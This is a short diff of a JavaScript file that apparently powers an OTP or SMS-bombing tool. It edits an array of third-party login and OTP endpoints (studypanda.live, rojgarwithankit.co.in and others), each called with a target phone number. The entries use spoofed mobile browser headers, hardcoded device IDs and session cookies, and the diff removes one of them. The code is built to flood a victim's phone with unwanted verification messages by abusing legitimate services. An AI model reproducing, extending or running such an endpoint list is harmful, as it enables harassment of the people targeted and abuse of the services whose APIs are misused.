@@ -47,8 +47,7 @@ a("Housing.com","SMS","https://login.housing.com/api/v2/send-otp","POST",{"Conte
     a("WA Old","WhatsApp","https://studypanda.live/api/nt-auth","POST",F,J({action:"check_user",mobile:n,device_id:"jituxpanda_access_84b6e11126404350b2943e69d91b1427mx0c2pi0",is_sms:"2"})),
     a("SciFun","SMS",`https://studypanda.live/api/scienceandfun/login?phone=${n}`,"GET",{}),
     a("Vibrant","SMS",`https://studypanda.live/api/vibrant/login?phone=${n}`,"GET",{}),
-    a("Rojgarwithankit","SMS","https://rojgarwithankit.co.in/api/app-session/otp-send","POST",{"accept":"application/json","accept-language":"en-US,en;q=0.9","content-type":"application/json","cookie":"base_url=https%3A%2F%2Frozgarapinew.teachx.in%2F; user_app_category=25; _dd_s_v2=aid=2bbb9928-4ccf-48dc-a73c-3a393535e432&id=ff101ad7-755b-4e9b-9a02-878c83b64c87&created=1798536254104&expire=1798537245289&c=0","origin":"https://rojgarwithankit.co.in","referer":"https://rojgarwithankit.co.in/","user-agent":"Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/137.0.0.0 Mobile Safari/537.36","x-device-id":"17c870f5-401d-4d3a-97b1-3ad4e83a70a8"},J({"phone":n,"purpose":"signup"}))
-  ];
+    ];
 }
 
 function splitUrl(fullUrl) {
